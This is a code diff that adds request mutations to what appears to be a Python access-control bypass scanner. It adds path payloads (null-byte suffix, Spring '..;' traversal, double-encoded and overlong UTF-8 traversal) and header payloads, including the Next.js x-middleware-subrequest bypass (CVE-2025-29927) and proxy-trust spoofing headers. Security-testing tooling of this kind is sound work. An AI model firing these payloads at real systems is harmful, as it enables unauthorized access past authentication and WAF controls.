@@ -155,6 +155,32 @@ def _generate_path_mutations(path: str) -> list[dict[str, Any]]:
             "description": "Toggles letter casing for case-insensitive routers (IIS/ASP.NET).",
         })
 
+    # 8. Null-byte truncation and Spring matrix traversal
+    mutations.append({
+        "name": "null_byte_suffix",
+        "category": "path_normalization",
+        "path": f"{clean_path}%00",
+        "description": "Appends URL-encoded null byte to truncate path validation filters.",
+    })
+    mutations.append({
+        "name": "spring_matrix_traversal",
+        "category": "path_normalization",
+        "path": f"{clean_path}/..;{clean_path}",
+        "description": "Spring Boot matrix path traversal desync (CVE-2020-5410).",
+    })
+    mutations.append({
+        "name": "double_encoded_dot_traversal",
+        "category": "path_normalization",
+        "path": f"/%252e%252e{clean_path}",
+        "description": "Double URL-encoded dot-dot traversal to bypass WAF path checks.",
+    })
+    mutations.append({
+        "name": "overlong_utf8_slash",
+        "category": "path_normalization",
+        "path": f"/%c0%af{clean_path.lstrip('/')}",
+        "description": "Overlong UTF-8 encoded slash to desynchronize reverse proxy decoders.",
+    })
+
     return mutations
 
 
@@ -242,6 +268,42 @@ def _generate_header_mutations(path: str) -> list[dict[str, Any]]:
             "category": "proxy_trust_spoofing",
             "headers": {"X-Forwarded-Proto": "https", "X-Forwarded-Scheme": "https"},
             "description": "Spoofs secure scheme to bypass protocol restriction filters.",
+        },
+        {
+            "name": "nextjs_middleware_subrequest_single",
+            "category": "proxy_trust_spoofing",
+            "headers": {"x-middleware-subrequest": "1"},
+            "description": "Next.js middleware authentication bypass (CVE-2025-29927).",
+        },
+        {
+            "name": "nextjs_middleware_subrequest_chain",
+            "category": "proxy_trust_spoofing",
+            "headers": {"x-middleware-subrequest": "1, 1"},
+            "description": "Next.js middleware subrequest chain bypass.",
+        },
+        {
+            "name": "nextjs_invoke_path",
+            "category": "proxy_trust_spoofing",
+            "headers": {"x-invoke-path": clean_path},
+            "description": "Next.js internal action routing invoke-path bypass.",
+        },
+        {
+            "name": "nextjs_middleware_prefetch",
+            "category": "proxy_trust_spoofing",
+            "headers": {"x-middleware-prefetch": "1"},
+            "description": "Next.js middleware prefetch evaluation mode bypass.",
+        },
+        {
+            "name": "x_forwarded_prefix_root",
+            "category": "proxy_trust_spoofing",
+            "headers": {"X-Forwarded-Prefix": "/"},
+            "description": "Spring / reverse proxy route prefix desynchronization.",
+        },
+        {
+            "name": "hop_by_hop_connection_smuggle",
+            "category": "proxy_trust_spoofing",
+            "headers": {"Connection": "close, X-Forwarded-For", "X-Forwarded-For": "127.0.0.1"},
+            "description": "Hop-by-hop header removal desynchronization across upstream proxies.",
         },
     ]
 
